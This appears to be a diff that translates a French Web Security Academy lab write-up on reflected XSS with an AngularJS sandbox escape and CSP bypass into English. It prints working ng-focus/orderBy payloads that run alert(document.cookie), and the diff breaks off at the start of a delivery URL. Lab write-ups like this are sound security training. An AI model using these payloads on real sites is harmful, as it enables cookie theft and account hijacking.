@@ -1,17 +1,36 @@
 ---
+description: >-
+  AngularJS Sandbox Escape with CSP notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: code
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# AngularJS Sandbox Escape with CSP
 
-# Évasion du sandbox AngularJS avec CSP
-
-### Reflected XSS with AngularJS sandbox escape and CSP
+### Reflected XSS with AngularJS Sandbox Escape and CSP
 
 {% embed url="https://portswigger.net/web-security/cross-site-scripting/contexts/client-side-template-injection/lab-angular-sandbox-escape-and-csp" %}
 
-Réaliser une attaque de type cross-site scripting réfléchie qui contourne la Content Security Policy, s’échappe du sandbox AngularJS et exécute `alert(document.cookie)`.
+Conduct a reflective cross-site scripting attack that bypasses the Content Security Policy, escapes from the AngularJS sandbox and runs `alert(document.cookie)`.
 
-**Observations**\
-Le site utilise une politique CSP qui empêche l’exécution de scripts provenant d’un domaine externe :
+**Comments**\
+The site uses a CSP policy that prevents script execution from an external domain:
 
 ```javascript
 default-src 'self'; script-src 'self'; style-src 'unsafe-inline' 'self'
@@ -19,13 +38,13 @@ default-src 'self'; script-src 'self'; style-src 'unsafe-inline' 'self'
 
 <figure><img src="../../.gitbook/assets/image (399).png" alt=""><figcaption></figcaption></figure>
 
-En consultant la cheat-sheet de PortSwigger, on identifie un vecteur AngularJS fonctionnel qui force l’évaluation via un filtre `orderBy` appliqué à l’événement `$event.composedPath()`.
+By consulting the PortSwigger cheat sheet, we identify a functional AngularJS vector that forces the evaluation via a `orderBy` filter applied to the `$event.composedPath()` event.
 
 {% embed url="https://portswigger.net/web-security/cross-site-scripting/cheat-sheet" %}
 
 <figure><img src="../../.gitbook/assets/image (400).png" alt=""><figcaption></figcaption></figure>
 
-* Pour déclencher une alerte :
+* To trigger an alert:
 
 ```javascript
 <input id=x ng-focus=$event.composedPath()|orderBy:'(z=alert)(1)'>
@@ -33,13 +52,13 @@ En consultant la cheat-sheet de PortSwigger, on identifie un vecteur AngularJS f
 
 <figure><img src="../../.gitbook/assets/image (401).png" alt=""><figcaption></figcaption></figure>
 
-* Pour afficher la valeur de `document.cookie` :
+* To display the value of `document.cookie`:
 
 ```javascript
 <input id=x ng-focus=$event.composedPath()|orderBy:'(z=alert)(document.cookie)'>
 ```
 
-Exemple d’URL construite pour livrer le payload et forcer l’exécution côté victime :
+Example of URL built to deliver payload and force execution on victim side:
 
 ```javascript
 <script>
